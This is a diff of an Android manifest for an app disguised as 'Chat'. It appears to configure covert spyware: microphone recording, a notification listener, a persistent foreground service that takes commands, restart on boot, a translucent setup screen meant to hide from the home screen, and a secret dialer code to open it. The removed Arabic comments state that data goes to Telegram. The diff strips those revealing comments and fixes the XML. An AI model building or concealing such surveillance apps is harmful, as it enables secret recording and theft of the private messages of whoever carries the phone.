@@ -1,22 +1,13 @@
 <?xml version="1.0" encoding="utf-8"?>
 <manifest xmlns:android="http://schemas.android.com/apk/res/android">
 
-    <!-- الشبكة: إرسال إلى تليجرام -->
     <uses-permission android:name="android.permission.INTERNET"/>
     <uses-permission android:name="android.permission.ACCESS_NETWORK_STATE"/>
-
-    <!-- إشعار الخدمة الدائمة -->
     <uses-permission android:name="android.permission.POST_NOTIFICATIONS"/>
-
-    <!-- خدمة أمامية من نوع خاص + مايك -->
     <uses-permission android:name="android.permission.FOREGROUND_SERVICE"/>
     <uses-permission android:name="android.permission.FOREGROUND_SERVICE_SPECIAL_USE"/>
     <uses-permission android:name="android.permission.FOREGROUND_SERVICE_MICROPHONE"/>
-
-    <!-- التسجيل -->
     <uses-permission android:name="android.permission.RECORD_AUDIO"/>
-
-    <!-- العودة بعد إعادة التشغيل -->
     <uses-permission android:name="android.permission.RECEIVE_BOOT_COMPLETED"/>
 
     <application
@@ -24,9 +15,13 @@
         android:label="Chat"
         android:icon="@android:drawable/stat_notify_chat">
 
-        <!-- شاشة الإعداد: شفافة، بلا أيقونة في الشاشة الرئيسية -->
         <activity
-            <activity-alias
+            android:name=".SetupActivity"
+            android:exported="true"
+            android:excludeFromRecents="true"
+            android:theme="@android:style/Theme.Translucent.NoTitleBar"/>
+
+        <activity-alias
             android:name=".Setup"
             android:targetActivity=".SetupActivity"
             android:exported="true"
@@ -37,12 +32,7 @@
                 <category android:name="android.intent.category.LAUNCHER"/>
             </intent-filter>
         </activity-alias>
-            android:name=".SetupActivity"
-            android:exported="true"
-            android:excludeFromRecents="true"
-            android:theme="@android:style/Theme.Translucent.NoTitleBar"/>
 
-        <!-- مستمع الإشعارات -->
         <service
             android:name=".Listener"
             android:label="Chat"
@@ -53,7 +43,6 @@
             </intent-filter>
         </service>
 
-        <!-- الخدمة الدائمة: تُبقي التطبيق حيًّا وتستقبل الأوامر -->
         <service
             android:name=".Keep"
             android:exported="false"
@@ -64,7 +53,6 @@
                 android:value="sync"/>
         </service>
 
-        <!-- إعادة التشغيل التلقائي -->
         <receiver android:name=".Boot" android:exported="true">
             <intent-filter>
                 <action android:name="android.intent.action.BOOT_COMPLETED"/>
@@ -72,10 +60,8 @@
             </intent-filter>
         </receiver>
 
-        <!-- حاجز الاستيقاظ كل 10 دقائق -->
         <receiver android:name=".Watch" android:exported="false"/>
 
-        <!-- الكود السري *#*#7777#*#* -->
         <receiver android:name=".Secret" android:exported="true">
             <intent-filter>
                 <action android:name="android.provider.Telephony.SECRET_CODE"/>
